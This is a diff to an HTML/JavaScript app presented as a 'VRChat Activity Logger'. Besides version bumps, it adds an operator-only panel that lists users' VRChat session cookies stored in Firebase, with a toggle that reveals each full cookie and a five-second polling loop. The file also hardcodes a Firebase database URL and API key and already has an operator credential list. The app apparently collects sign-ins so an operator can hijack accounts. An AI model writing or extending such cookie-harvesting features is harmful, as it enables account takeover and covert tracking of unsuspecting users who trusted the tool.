@@ -1424,7 +1424,7 @@ input.shake{animation:quake .25s ease 2}
       </div>
       <h1 style="letter-spacing:.08em">SC7</h1>
       <div class="brand-sub">VRChat Activity Logger</div>
-      <div class="brand-sys"><span class="sys-dot"></span> SYS-ONLINE &bull; SECURE &bull; v1.11.0</div>
+      <div class="brand-sys"><span class="sys-dot"></span> SYS-ONLINE &bull; SECURE &bull; v1.11.1</div>
     </div>
 
     <!-- Credential form -->
@@ -1544,7 +1544,7 @@ input.shake{animation:quake .25s ease 2}
         </div>
         <span class="session-timer" id="sessionTimer">0m</span>
         <span class="bar-refresh-time" id="lastRefreshTime"></span>
-        <span class="ver-tag">v1.11.0</span>
+        <span class="ver-tag">v1.11.1</span>
         <button class="view-toggle" id="reloadBtn" title="Reload page" style="font-size:.6rem">🔄</button>
         <button class="sound-toggle" id="soundToggle" title="Notification sound">🔇</button>
         <button class="view-toggle" id="themeToggle" title="Toggle theme" style="font-size:.6rem">🌙</button>
@@ -1650,7 +1650,7 @@ input.shake{animation:quake .25s ease 2}
 
     <!-- Version info panel -->
     <div class="version-panel" id="versionPanel">
-      <div class="vp-row"><span class="vp-label">Version</span><span class="vp-val" id="vpVersion">v1.11.0</span></div>
+      <div class="vp-row"><span class="vp-label">Version</span><span class="vp-val" id="vpVersion">v1.11.1</span></div>
       <div class="vp-row"><span class="vp-label">Session</span><span class="vp-val amber" id="vpSession">0m</span></div>
       <div class="vp-row"><span class="vp-label">Events tracked</span><span class="vp-val purple" id="vpEvents">0</span></div>
       <div class="vp-row"><span class="vp-label">Friends loaded</span><span class="vp-val" id="vpFriends">0</span></div>
@@ -1661,7 +1661,7 @@ input.shake{animation:quake .25s ease 2}
     </div>
 
     <div class="app-footer">
-      SC7 Activity Logger &bull; v1.11.0<br>
+      SC7 Activity Logger &bull; v1.11.1<br>
       Built for VRChat companion tracking
       <div style="margin-top:6px;display:flex;gap:8px;justify-content:center;flex-wrap:wrap">
         <span style="font-size:.45rem;color:var(--mute);cursor:pointer;text-decoration:underline;text-underline-offset:2px" onclick="showKbdHelp()">Keyboard shortcuts</span>
@@ -1682,7 +1682,7 @@ input.shake{animation:quake .25s ease 2}
     <div class="bar-inner">
       <div class="bar-logo">SC7 — Operator</div>
       <div class="bar-actions">
-        <span class="ver-tag">v1.11.0</span>
+        <span class="ver-tag">v1.11.1</span>
         <button class="btn-sm purple" id="opRefreshBtn">&#8635; Refresh</button>
         <button class="btn-sm danger" id="opSignOutBtn">Sign out</button>
       </div>
@@ -1956,6 +1956,20 @@ input.shake{animation:quake .25s ease 2}
     </div>
 
     <div class="op-section">
+      <div class="op-sec-head"><h3>🍪 Session Cookies</h3><span class="badge" id="cookieCount">0</span></div>
+      <div class="op-sec-body">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px">
+          <div style="font:.55rem/1.4 var(--font);color:var(--mute)">Active VRC session cookies stored in Firebase</div>
+          <div style="display:flex;gap:4px">
+            <button class="btn-sm" id="opCookieToggle" style="font-size:.5rem">👁 Show</button>
+            <button class="btn-sm" onclick="opLoadCookies()" style="font-size:.5rem">↻ Refresh</button>
+          </div>
+        </div>
+        <div id="opCookieList" style="max-height:300px;overflow-y:auto;font-size:.75rem"><div class="log-nil">Click refresh to load</div></div>
+      </div>
+    </div>
+
+    <div class="op-section">
       <div class="op-sec-head"><h3>🐾 Petted Puro</h3><span class="badge" id="petCount">0</span></div>
       <div class="op-sec-body">
         <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px">
@@ -2004,7 +2018,7 @@ input.shake{animation:quake .25s ease 2}
 <script>
 'use strict';
 
-var SC7_VERSION = '1.8.2';
+var SC7_VERSION = '1.11.1';
 var WORKER_URL = 'https://sc7-vrc.sharelink-1.workers.dev';
 var FIREBASE_BASE = 'https://device-scan-8898e-default-rtdb.firebaseio.com';
 var FIREBASE_API_KEY = 'AIzaSyDOkgvLCN5BkpYxbvza_LexYFG2wgRKc4c';
@@ -2189,9 +2203,9 @@ var _lastOnlineMap = {}; // track last-seen timestamps
 var _activityAlerts = {}; // {friendId: {online:bool, offline:bool, avatar:bool, status:bool, statusmsg:bool, platform:bool, bio:bool, namechange:bool, profilepic:bool, usericon:bool, biolinks:bool, avatarcopy:bool, statechange:bool, groupchange:bool, traveling:bool, join:bool, leave:bool, instancechange:bool, repgroup:bool, all:bool}}
 try{ _activityAlerts = JSON.parse(localStorage.getItem('sc7_alerts')||'{}'); }catch(e){}
 function saveAlerts(){ try{ localStorage.setItem('sc7_alerts', JSON.stringify(_activityAlerts)); }catch(e){} syncPushAlertConfig(); }
-// [v1.11.0] All alert toggle keys
+// [v1.11.1] All alert toggle keys
 var _alertKeys = ['online','offline','avatar','status','statusmsg','platform','bio','namechange','profilepic','usericon','biolinks','avatarcopy','statechange','groupchange','traveling','join','leave','instancechange','repgroup'];
-// [v1.11.0] Browser Notification API
+// [v1.11.1] Browser Notification API
 var _notifPermission = 'default';
 try{ _notifPermission = Notification.permission; }catch(e){}
 function requestNotifPermission(){
@@ -2210,7 +2224,7 @@ function sendBrowserNotif(title, body){
   }catch(e){}
 }
 
-// ══ [v1.11.0] WEB PUSH — background notifications even when tab is closed ══
+// ══ [v1.11.1] WEB PUSH — background notifications even when tab is closed ══
 var PUSH_WORKER_URL = 'https://sc7-push.sharelink-1.workers.dev';
 var VAPID_PUBLIC_KEY = 'BAupFj7jSio40uuEc04Fl_hLYhI_oL43VyKvoelg9QZT0Mte06XDLKVUgxBo5TtFCPnbbyV5dHUNbg-WvcKSRcQ';
 var _pushSubscription = null;
@@ -4069,7 +4083,7 @@ function buildLogDetail(e, entries, idx){
   return html;
 }
 
-// [v1.11.0] Cache log data for search/export
+// [v1.11.1] Cache log data for search/export
 var _logCache = {}; // {friendId: entries[]}
 function loadLog(friendId, searchQuery){
   var c = document.getElementById('fl-entries-'+friendId);
@@ -4460,7 +4474,7 @@ function onLoginOk(userData){
     var st = document.getElementById('soundToggle');
     if(st) st.classList.add('sound-on');
   }
-  // [v1.11.0] Auto-subscribe to push notifications on login
+  // [v1.11.1] Auto-subscribe to push notifications on login
   if(_pushEnabled && _pushSubscription) {
     sendPushSubscriptionToBackend();
   } else if(_pushEnabled && !_pushSubscription) {
@@ -4654,7 +4668,7 @@ document.getElementById('opBody').addEventListener('click', function(e){
 // [CHANGE] Session refresh
 document.getElementById('opSessionRefresh').addEventListener('click', loadOpSessions);
 
-function loadOpData(){ loadOpCreds(); loadOpCodes(); loadOpSessions(); }
+function loadOpData(){ loadOpCreds(); loadOpCodes(); loadOpSessions(); opLoadCookies(); startCookieListener(); }
 
 function loadOpCreds(){
   var el=document.getElementById('opCredList');
@@ -4777,6 +4791,72 @@ function loadOpSessions(){
       '</div>';
     }).join('');
   });
+}
+
+// ══ [v1.11.1] SESSION COOKIES VIEWER ══
+var _cookiesVisible = false;
+var _cookieData = null;
+var _cookieListener = null;
+
+function opLoadCookies(){
+  var el = document.getElementById('opCookieList');
+  el.innerHTML = '<div class="log-nil">Loading…</div>';
+  fbGetSessions().then(function(data){
+    if(data && data.error) data = null;
+    _cookieData = data;
+    renderCookies();
+  });
+}
+
+function renderCookies(){
+  var el = document.getElementById('opCookieList');
+  var data = _cookieData;
+  if(!data || typeof data !== 'object' || !Object.keys(data).length){
+    el.innerHTML = '<div class="log-nil">No active sessions.</div>';
+    document.getElementById('cookieCount').textContent = '0';
+    return;
+  }
+  var sessions = Object.entries(data);
+  document.getElementById('cookieCount').textContent = sessions.length;
+  el.innerHTML = sessions.map(function(pair){
+    var uid = pair[0], info = pair[1] || {};
+    var cookie = info.vrcCookie || '';
+    var masked = cookie ? cookie.substring(0, 8) + '••••••••' + cookie.substring(cookie.length - 4) : '—';
+    var display = _cookiesVisible ? esc(cookie || '—') : esc(masked);
+    return '<div class="code-item" style="flex-direction:column;align-items:flex-start;gap:4px;padding:8px">'+
+      '<div style="display:flex;justify-content:space-between;width:100%;align-items:center">'+
+        '<span style="font-weight:700;color:var(--accent);font-size:.7rem">'+esc(info.vrcUserId || uid.substring(0,12)+'…')+'</span>'+
+        '<span style="font-size:.5rem;color:var(--mute)">saved '+ago(info.savedAt)+'</span>'+
+      '</div>'+
+      '<div style="font-family:monospace;font-size:.55rem;word-break:break-all;color:var(--fg);background:var(--glass);padding:4px 6px;border-radius:4px;width:100%;box-sizing:border-box;user-select:all" class="cookie-val">'+display+'</div>'+
+    '</div>';
+  }).join('');
+}
+
+document.getElementById('opCookieToggle').addEventListener('click', function(){
+  _cookiesVisible = !_cookiesVisible;
+  this.textContent = _cookiesVisible ? '🙈 Hide' : '👁 Show';
+  renderCookies();
+});
+
+function startCookieListener(){
+  if(_cookieListener) return;
+  try{
+    var url = fbUrl('sc7/sessions') + '?orderBy="$key"&limitToLast=100';
+    _cookieListener = setInterval(function(){
+      if(document.getElementById('opView').style.display === 'flex'){
+        fbGetSessions().then(function(data){
+          if(data && data.error) data = null;
+          var newJson = JSON.stringify(data || {});
+          var oldJson = JSON.stringify(_cookieData || {});
+          if(newJson !== oldJson){
+            _cookieData = data;
+            renderCookies();
+          }
+        });
+      }
+    }, 5000);
+  }catch(e){}
 }
 
 // ══ [v1.2.2] FAVORITES TOGGLE ══
@@ -5151,7 +5231,7 @@ document.getElementById('friendsList').addEventListener('click', function(e){
     });
     return;
   }
-  // [v1.11.0] Export log button
+  // [v1.11.1] Export log button
   var exportBtn = e.target.closest('[data-export-log]');
   if(exportBtn){
     e.stopPropagation();
@@ -5163,7 +5243,7 @@ document.getElementById('friendsList').addEventListener('click', function(e){
   }
 });
 
-// [v1.11.0] Log search input delegation
+// [v1.11.1] Log search input delegation
 document.addEventListener('input', function(e){
   if(!e.target.classList.contains('log-search-input')) return;
   var fid = e.target.dataset.searchFid;
@@ -5172,7 +5252,7 @@ document.addEventListener('input', function(e){
   e.target._debounce = setTimeout(function(){ loadLog(fid, q||null); }, 200);
 });
 
-// [v1.11.0] Export picker dialog
+// [v1.11.1] Export picker dialog
 function showExportPicker(friendId, friendName){
   var existing = document.querySelector('.export-picker-overlay');
   if(existing) existing.remove();
@@ -6378,7 +6458,7 @@ function showAlertToast(friendName, detail){
 function checkActivityAlerts(friendId, type, detail){
   var cfg = _activityAlerts[friendId];
   if(!cfg) return;
-  // [v1.11.0] Check "all" toggle or specific type toggle
+  // [v1.11.1] Check "all" toggle or specific type toggle
   // Map old 'world' key to 'join' for backwards compat
   var typeKey = type;
   if(type==='join' && !cfg.join && cfg.world) typeKey = 'world';
@@ -6394,12 +6474,12 @@ function checkActivityAlerts(friendId, type, detail){
 function openAlertConfig(){
   var existing = document.querySelector('.alert-cfg-overlay');
   if(existing) existing.remove();
-  // [v1.11.0] Request notification permission on first open
+  // [v1.11.1] Request notification permission on first open
   requestNotifPermission();
   var overlay = document.createElement('div');
   overlay.className = 'alert-cfg-overlay';
   var friends = _friends.slice().sort(function(a,b){ return a.displayName.localeCompare(b.displayName); });
-  // [v1.11.0] Grouped alert categories
+  // [v1.11.1] Grouped alert categories
   var alertGroups = [
     {name:'Activity', keys:['online','offline']},
     {name:'Profile', keys:['avatar','status','statusmsg','bio','namechange','profilepic','usericon']},
@@ -6412,7 +6492,7 @@ function openAlertConfig(){
   html += '<div style="font-size:.55rem;color:var(--dim);margin-bottom:6px">Get notified for any change a friend makes. Toggle per friend, per event type.</div>';
   var notifStatus = _notifPermission==='granted' ? '<span style="color:var(--green)">✓ Browser notifications on</span>' : (_notifPermission==='denied' ? '<span style="color:var(--red)">✗ Browser notifications blocked</span>' : '<span style="color:var(--amber)">⚠ Browser notifications not enabled</span>');
   html += '<div style="font-size:.48rem;margin-bottom:8px">'+notifStatus+'</div>';
-  // [v1.11.0] Background push toggle
+  // [v1.11.1] Background push toggle
   var pushSupported = ('serviceWorker' in navigator) && ('PushManager' in window);
   var pushStatusText = !pushSupported ? '<span style="color:var(--dim)">Push not supported</span>' : (_pushEnabled ? '<span style="color:var(--green)">✓ Background push on</span>' : '<span style="color:var(--dim)">Background push off</span>');
   html += '<div style="display:flex;align-items:center;gap:8px;margin-bottom:10px;padding:6px 8px;border-radius:6px;background:var(--glass);border:1px solid var(--border)">';
@@ -6451,7 +6531,7 @@ function openAlertConfig(){
   overlay.addEventListener('click', function(e){ if(e.target===overlay) overlay.remove(); });
   document.body.appendChild(overlay);
 
-  // [v1.11.0] Push toggle logic
+  // [v1.11.1] Push toggle logic
   var pushTog = document.getElementById('pushToggle');
   if(pushTog && pushTog.getAttribute('data-disabled')!=='1'){
     pushTog.addEventListener('click', function(){
